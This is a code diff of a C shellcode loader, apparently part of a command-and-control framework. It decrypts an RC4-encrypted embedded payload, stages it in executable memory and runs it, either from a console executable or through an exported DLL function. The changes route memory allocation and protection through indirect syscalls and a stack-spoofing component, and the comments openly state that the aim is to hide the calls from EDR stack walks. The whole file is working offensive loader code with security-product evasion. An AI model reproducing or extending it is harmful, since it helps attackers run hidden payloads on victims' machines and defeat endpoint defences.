@@ -1,12 +1,18 @@
 /*
- * Minimal in-process shellcode runner. Selected with --inject self and built
- * as a plain executable: no staged DLL, no reflective mapping, no injection,
- * no syscall spoofing, no child process.
+ * In-process shellcode runner. Selected with --inject self and built as a
+ * plain executable (console main) or a DLL exporting Run(): no staged DLL, no
+ * reflective mapping, and no injection into another process.
  *
- * The embedded blob is RC4-encrypted at rest. This file decrypts it, copies it
- * into one private allocation, marks the allocation executable, and calls the
- * entry. The process stays resident after the call so a payload that returns
- * from its first thread cannot be torn down by the host exiting.
+ * "No injection" is not "no evasion". This container issues the same NT
+ * syscalls as the injected loader, so it carries the same ntsys indirect-
+ * syscall layer, and with NTSYS_SMW the same SilentMoonwalk desync spoofer:
+ * the allocation, protection, mapping, and close calls below run through the
+ * shared resolver instead of the imported kernel32 wrappers.
+ *
+ * The embedded blob is RC4-encrypted at rest. This file decrypts it, stages it
+ * in a private allocation or a file-backed section view, marks it executable,
+ * and calls the entry. The process stays resident after the call so a payload
+ * that returns from its first thread cannot be torn down by the host exiting.
  */
 #include <windows.h>
 #include <winsock2.h>
@@ -18,11 +24,12 @@
 
 #include "api.h"
 #include "config.h"
+#include "ntsys.h"
 #include "util/rc4.h"
 #include "winapi.h"
 
-#if !defined(SELF_LOAD) || !defined(STAGED_LOADER_MINIMAL)
-#error "selfload.c requires SELF_LOAD and STAGED_LOADER_MINIMAL"
+#if !defined(SELF_LOAD) || !defined(STAGED_LOADER_SELF)
+#error "selfload.c requires SELF_LOAD and STAGED_LOADER_SELF"
 #endif
 
 extern const unsigned char staged_loader_payload_start[];
@@ -58,6 +65,43 @@ static void erase_bytes(const void *ptr, size_t len) {
   (void)VirtualProtect((void *)start, (SIZE_T)(end - start), old, &old);
 }
 
+/* self_alloc commits RW memory in this process. It prefers the indirect
+ * syscall layer so the allocation is not an imported VirtualAlloc call site,
+ * and with NTSYS_SMW the syscall is issued through the desync spoofer, so an
+ * EDR stack walk sees a kernelbase thread root instead of this image. The
+ * Win32 path is a fallback for a host where the gadget or spoofer setup
+ * fails. */
+static void *self_alloc(size_t size) {
+#if NTSYS_HAVE
+  if (ntsys_ready()) {
+    void *base = NULL;
+    SIZE_T region = size;
+    if (ntsys_alloc_rw(GetCurrentProcess(), &base, &region)) {
+      return base;
+    }
+  }
+#endif
+  return c2_win_alloc(NULL, size, PAGE_READWRITE);
+}
+
+/* self_protect_rx makes the staged blob executable. Same routing as
+ * self_alloc: indirect syscall first, Win32 fallback. */
+static int self_protect_rx(void *base, size_t size) {
+#if NTSYS_HAVE
+  if (ntsys_ready()) {
+    void *addr = base;
+    SIZE_T region = size;
+    if (ntsys_protect_rx(GetCurrentProcess(), &addr, &region)) {
+      return 1;
+    }
+  }
+#endif
+  {
+    DWORD old = 0;
+    return VirtualProtect(base, size, PAGE_EXECUTE_READ, &old) != 0;
+  }
+}
+
 static int run_payload(void) {
   const size_t enc_len =
       (size_t)(staged_loader_payload_end - staged_loader_payload_start);
@@ -66,7 +110,6 @@ static int run_payload(void) {
   unsigned char *plain = NULL;
   size_t plain_len = 0;
   void *image = NULL;
-  DWORD old = 0;
 
   if (rc4_decrypt_alloc(staged_loader_payload_start, enc_len,
                         staged_loader_key_start, key_len, &plain,
@@ -79,7 +122,7 @@ static int run_payload(void) {
    * needed. */
   erase_bytes(staged_loader_key_start, key_len);
   erase_bytes(staged_loader_payload_start, enc_len);
-  image = c2_win_alloc(NULL, plain_len, PAGE_READWRITE);
+  image = self_alloc(plain_len);
   if (image == NULL) {
     SecureZeroMemory(plain, plain_len);
     free(plain);
@@ -89,7 +132,7 @@ static int run_payload(void) {
   SecureZeroMemory(plain, plain_len);
   free(plain);
 
-  if (!VirtualProtect(image, plain_len, PAGE_EXECUTE_READ, &old)) {
+  if (!self_protect_rx(image, plain_len)) {
     c2_win_free(image);
     return 1;
   }
@@ -100,8 +143,20 @@ static int run_payload(void) {
   return 0;
 }
 
+#ifndef SELF_DLL
 int main(void) {
   if (c2_win_api_init() != 0)
     return 1;
   return run_payload();
 }
+#else
+/* DLL container: the same in-process path, entered through the exported Run()
+ * that the module's dll format documents. A host that LoadLibrary/maps the
+ * image and calls Run runs the payload without a stage DLL or a child
+ * process. Run does not return on success: the payload parks the thread. */
+__declspec(dllexport) int __cdecl Run(void) {
+  if (c2_win_api_init() != 0)
+    return 1;
+  return run_payload();
+}
+#endif
